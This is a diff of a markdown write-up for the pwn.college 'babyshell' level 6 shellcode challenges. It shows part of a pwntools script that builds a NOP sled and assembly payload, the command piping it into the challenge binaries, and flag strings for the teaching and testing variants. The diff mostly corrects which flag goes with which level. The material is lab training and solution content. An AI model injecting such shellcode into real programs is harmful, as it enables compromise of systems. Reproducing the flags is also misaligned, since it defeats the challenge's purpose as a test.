@@ -53,11 +53,10 @@ sys.stdout.buffer.write(b"\x90" * 4096 + asm("""
     mov     [0x00000000013380d1], bx
     mov     ecx, ecx    
 """, arch="amd64", os="linux"))
-""", arch="amd64", os="linux"))
 ```
 ```bash
 python3 babyshell.py | /babyshell_level6_teaching1
-# pwn_college{8c57b2087017c952366f25952a3fd790a52676cc}
+# pwn_college{df8395407ab287440d1da9335f4841fd13bbb12f}
 ```
 </details>
 
@@ -65,8 +64,8 @@ python3 babyshell.py | /babyshell_level6_teaching1
   <summary>testing1</summary>
 
 ```python
-python3 babyshell.py | /babyshell_level6_testing2
-# pwn_college{697ad6cd4fa1f7c60a3e6d7671d24511347ca8bf}
+python3 babyshell.py | /babyshell_level6_testing1
+# pwn_college{8c57b2087017c952366f25952a3fd790a52676cc}
 ```
 </details>
 
@@ -74,7 +73,7 @@ python3 babyshell.py | /babyshell_level6_testing2
   <summary>testing2</summary>
 
 ```python
-python3 babyshell.py | /babyshell_level4_testing2
-# pwn_college{e3fbf99bcb53408325904819b0cf9dbca63bca75}
+python3 babyshell.py | /babyshell_level6_testing2
+# pwn_college{697ad6cd4fa1f7c60a3e6d7671d24511347ca8bf}
 ```
 </details>
